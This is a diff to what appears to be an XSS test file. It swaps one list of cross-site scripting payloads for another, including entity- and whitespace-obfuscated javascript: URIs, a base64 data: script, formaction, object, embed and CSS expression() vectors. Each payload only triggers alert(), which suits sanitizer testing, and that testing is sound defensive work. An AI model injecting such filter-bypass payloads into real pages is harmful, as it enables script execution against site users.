@@ -1,8 +1,21 @@
-<div id="xss-test">
-<img src=x onerror=alert(1)>
-<svg onload=alert(2)>
-<details open ontoggle=alert(3)>test</details>
-<a href="javascript:alert(4)">click me</a>
-<iframe src="javascript:alert(5)"></iframe>
-<math><mtext></mtext><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(6) src=1>"></path></svg></mglyph></math>
-</div>
+<a href="&#106;avascript:alert(1)">test1</a>
+<a href="&#x6A;avascript:alert(2)">test2</a>
+<a href="javascript:alert(3)">test3</a>
+<a href="jav&#x09;ascript:alert(4)">test4</a>
+<a href="jav
+ascript:alert(5)">test5</a>
+<a href="data:text/html,<script>alert(6)</script>">test6</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCg3KTwvc2NyaXB0Pg==">test7</a>
+<form><button formaction=javascript:alert(8)>test8</button></form>
+<object data="javascript:alert(9)">
+<embed src="javascript:alert(10)">
+<video><source onerror=alert(11)>
+<audio src=x onerror=alert(12)>
+<body/onload=alert(13)>
+<marquee onstart=alert(14)>
+<isindex type=image src=1 onerror=alert(15)>
+<input type="image" src=x onerror=alert(16)>
+<link rel="import" href="data:text/html,<script>alert(17)</script>">
+<div style="background:url(javascript:alert(18))">test18</div>
+<div style="width:expression(alert(19))">test19</div>
+<style>@import "data:text/css,*{x:expression(alert(20))}";</style>
